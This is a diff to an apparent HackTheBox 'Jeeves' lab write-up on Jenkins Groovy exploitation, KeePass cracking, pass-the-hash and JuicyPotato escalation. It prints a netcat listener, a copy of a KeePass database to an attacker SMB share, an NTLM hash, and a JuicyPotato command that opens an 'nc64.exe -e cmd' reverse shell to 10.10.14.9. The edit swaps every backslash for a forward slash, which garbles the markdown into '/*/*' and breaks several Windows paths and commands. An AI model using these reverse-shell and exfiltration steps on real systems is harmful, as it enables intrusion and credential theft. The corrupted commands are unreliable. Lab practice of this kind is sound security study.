@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Jeeves HackTheBox Medium Windows machine writeup covering Jenkins exploitation
   (Groovy Script Console), Breaking KeePass, PassTheHash (Psexec), and
@@ -159,13 +159,13 @@ println "ipconfig".execute().text
 
 To obtain remote access, we proceed as follows:
 
-1. \*\* Listen to our machine on port 443\*\*:
+1. /*/* Listen to our machine on port 443/*/*:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-2. \*\* Run the following script in the Groovy\*\* console to establish a shell reverse:
+2. /*/* Run the following script in the Groovy/*/* console to establish a shell reverse:
 
 {% code overflow="wrap" %}
 ```groovy
@@ -190,18 +190,18 @@ In the **Documents** directory of the user **Kosure**, we find a file with the *
 
 <figure><img src="../../../.gitbook/assets/{B4F89894-B8DC-43D7-8F49-C5C0AD0387CD}.png" alt=""><figcaption></figcaption></figure>
 
-\*\* Transfer from Keepass file to our host machine\*\*\
+/*/* Transfer from Keepass file to our host machine/*/*/
 We create an SMB server from our Linux machine to transfer the file. For this we use `smbserver.py`:
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-**Transfer from Windows**\
+**Transfer from Windows**/
 From Windows machine, we copy the **CEH.kdbx** file to our host machine:
 
 ```powershell
-copy C:\Users\kohsuke\Documents\CEH.kdbx \\10.10.14.9\share\
+copy C:/Users/kohsuke/Documents/CEH.kdbx //10.10.14.9/share/
 ```
 
 <figure><img src="../../../.gitbook/assets/image (895).png" alt=""><figcaption></figcaption></figure>
@@ -244,7 +244,7 @@ After entering the **moonshine1** password, we access several passwords, includi
 aad3b435b51404eeaad3b435b51404ee:e0fb1fb85756c24235ff238cbe81fe00
 ```
 
-#### \*\* Audit of NTLM v2 hash with CrackMapExec\*\*
+#### /*/* Audit of NTLM v2 hash with CrackMapExec/*/*
 
 We check if the hash corresponds to an account **Administrator** with **CrackMapExec**:
 
@@ -294,8 +294,8 @@ smbserver.py share $(pwd) -smb2support
 
 **Transfer files to the target machine** using `Invoke-WebRequest`:
 
-<pre class="language-powershell"><code class="lang-powershell"><strong>copy \\10.10.14.9\share\JP.exe
-</strong>copy \\10.10.14.9\share\nc64.exe
+<pre class="language-powershell"><code class="lang-powershell"><strong>copy //10.10.14.9/share/JP.exe
+</strong>copy //10.10.14.9/share/nc64.exe
 </code></pre>
 
 <figure><img src="../../../.gitbook/assets/{061A85D2-FCDB-4478-AE90-B9D23EC15D76}.png" alt=""><figcaption></figcaption></figure>
@@ -305,7 +305,7 @@ smbserver.py share $(pwd) -smb2support
 We will now run JuicyPotato to get a privileged session. The following command launches JuicyPotato, which runs `cmd.exe` with high privileges and initiates a connection to our attack machine via Netcat:
 
 ```powershell
-.\JP.exe -t * -l 1337 -p C:\Windows\System32\cmd.exe -a "/c C:\Windows\Temp\privesc\nc64.exe -e cmd 10.10.14.9 1234"
+./JP.exe -t * -l 1337 -p C:/Windows/System32/cmd.exe -a "/c C:/Windows/Temp/privesc/nc64.exe -e cmd 10.10.14.9 1234"
 ```
 
 **Login to High Session**
@@ -329,7 +329,7 @@ rlwrap nc -nvlp 1234
 We begin by checking if the **hm.txt** file located on the user's desktop **Administrator** contains alternative data streams. To do this, we use the following command:
 
 ```bash
-dir /r C:\Users\Administrator\Desktop\hm.txt
+dir /r C:/Users/Administrator/Desktop/hm.txt
 ```
 
 This command lists all alternative data streams associated with **hm.txt** file. If an alternative data stream is present, it will be displayed.
@@ -341,7 +341,7 @@ This command lists all alternative data streams associated with **hm.txt** file.
 If we find an alternative data stream associated with the file, we can display its content with the following command:
 
 ```powershell
-more < C:\Users\Administrator\Desktop\hm.txt:root.txt
+more < C:/Users/Administrator/Desktop/hm.txt:root.txt
 ```
 
 This allows us to read the content of the **root.txt** stream and recover the **flag root:)**
